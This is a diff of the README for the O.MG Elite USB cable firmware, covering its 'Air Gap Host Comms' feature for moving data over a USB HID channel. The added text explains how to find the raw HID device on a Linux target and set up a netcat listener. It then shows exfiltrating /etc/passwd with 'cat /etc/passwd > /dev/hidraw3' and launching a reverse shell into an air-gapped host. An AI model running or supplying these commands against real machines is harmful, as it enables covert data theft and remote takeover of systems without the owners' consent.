@@ -14,36 +14,74 @@ When you apply the change, your device will apply the new values and reboot.
 
 ## Air Gap Host Comms (Early Access) ##
 Air Gap Host Comms (HIDX) is a bi-directional data transfer pathway using a USB control channel as a raw socket.
-The O.MG Elite devices serve as a relay for said socket using its WiFi Radio to a "Catcher" server. 
+The O.MG Elite devices serve as a relay for said socket using its WiFi Radio to a "Catcher" server such as _netcat_. 
 Additional implementations that only rely on the WebUI are coming soon.
 
-You can host the catcher server by installing the Go Programming Language via [https://go.dev/doc/install](https://go.dev/doc/install).
-Next, download the Catcher server from: [/HIDX/Server - Go/server.go](https://github.com/O-MG/O.MG-Firmware/tree/beta/tools/HIDX/Server%20-%20Go/server.go)
-Run the Catcher server via the command: go run server.go
+Right now as part of Early Access, Linux systems are supported as part of our reference implementations. Other operating systems coming later, however any operating system that supports raw HID access from the operating can be supported. 
 
-This will create a service hosted on your computer. 
-Note the "listening address" and "port number" displayed in your terminal.
+Please note due to limitations of the USB Specification, the maximum size of a packet sent over the Air Gap Comms system is 64 bytes at this time. Keep below that size to ensure you do not cause a reset on the USB Bus.
 
-Next, upgrade your O.MG Elite device to our Beta branch using Chrome and our [WebFlasher](https://o-mg.github.io/WebFlasher/).
+### Identifying the endpoint ### 
 
-Next, connect to the O.MG WebUI, open the Settings menu, Net menu, and scroll to the HIDX Settings section.
-Enter the "HIDX Server Address" and "HIDX Port Number" that was displayed earlier in the "Catcher Server" step.
-Click the slider for "Enable HIDX On Boot", and finally click the "Change Settings" button. 
+After plugging in your OMG Device you must identify the HID Endpoint to use. Setting a specific VID/PID can help with this identification and can be used to automate process. These instructions demonstrate how to manually identify the device.
 
-The O.MG Device will reboot and apply the new settings.
+On Linux you can run the `dmesg` command to identify which HID Device:
+![HID Device Mapping](https://i.imgur.com/fUlsnck.png)
+OMG Elite devices come with three HID endpoints, the HID endpoint you want to pick the last device listed in the logs. In this example _0003:D3C0:D34d.033_ identifies as raw HID device `hidraw3`. Make sure to identify which device it is as different targets may have existing raw HID devices. 
 
-Assuming the O.MG Device and Catcher Server have IP Connectivity between one another, at this point you should see an entry in the Catcher Server console for "Device Connected: <IP Address>:<Port Number>"
+For these examples, we will be using `/dev/hidraw3`. 
 
-Finally, you will want to run the Stage1 payload for your Target OS.
+### Creating the Destination Listener  ###
 
-On Windows, use the PowerShell version: [stage1.ps1](https://github.com/O-MG/O.MG-Firmware/tree/beta/tools/HIDX/Client%20-%20PowerShell/stage1.ps1)
-On macOS or Linux, use the Python version: [usbtest.py](https://github.com/O-MG/O.MG-Firmware/tree/beta/tools/HIDX/Client%20-%20Python/usbtest.py)
+Any language or tool that supports a listening TCP socket can be used with the OMG Air Gap Comms. The easiest example is utilizing `nc` (netcat) to create a persistent listener to get and send traffic.
 
-Run the applicable script on the Target OS, and now the Target will be able to communicate with the HIDX socket.
+To begin, from the OMG Device Web Interface and navigate to Settings->Net to configure the HIDX options. Enter a IPv4 address and port in the HIDX section of the interface, enable HIDX at Boot, and then hit apply. Please note you may need to restart the cable after applying. In our examples we will use port 1234. 
 
-In either script, you can call the "send" command to transfer data to the Catcher server.
-Data is transferred in 64 Byte binary packets.a
-On receipt, the Catcher server will print the output to the console.
+On the destination host for a simple listener you can do the following
+
+```bash
+nc -kvl 0.0.0.0 1234
+```
+(Note, `ncat` provides additional features such as showing source IP connection)
+
+More advanced connections can be possible utilizing custom tooling in the language of your choice and you can even design a custom (ascii) protocol for target and destination to communicate over. More advanced examples may be available in the `tools/HIDX` folder of the GitHub Firmware Repository.
+
+### Directional Access ### 
+
+The raw HID endpoint can be directional or unidirectional. Directional access can be used for payloads to exfiltrate data as part of your payload. As a simple proof of concept you can directly write to the socket using `echo` or `cat`.
+
+On the Target Host also known as the USB Host (Since the OMG Device is plugged in):
+```bash
+cat /etc/passwd > /dev/hidraw3
+```
+Will send the contents of `/etc/passwd` over the device to your configured destination.
+
+### Biirectional Access ### 
+
+A proof of concept is provided in the `tools/HIDX` folder which provides an example of how to connect Using the example code `hidhostpoc.py` you can create a reverse shell allowing full access into a host not connected to the same network as yourself. 
+
+To launch you need python3, no other dependencies are required at this time. Run the following command with the appropriate hid endpoint.  
+
+```bash
+python3 hidhostpoc.py /dev/hidraw3
+```
+You should see the following aoutput if successful:
+```
+Ready
+In Listener
+Running...
+```
+From there on your target host:
+[args: keep alive, verbose, listen]
+```bash
+nc -kvl 0.0.0.0 1234`
+Listening on 0.0.0.0 1234
+```
+Wait for the OMG Device to connect you will see:
+```
+Connection received on 0 34132
+```
+Where `34132` is a random ephimeral port.  Once the OMG Device is connected you can run commands, you may need to hit enter twice to ensure command is sent. 
 
 ## C2 (Early Access) ##
 Control your O.MG Devices from anywhere. Control a fleet of them if you need!
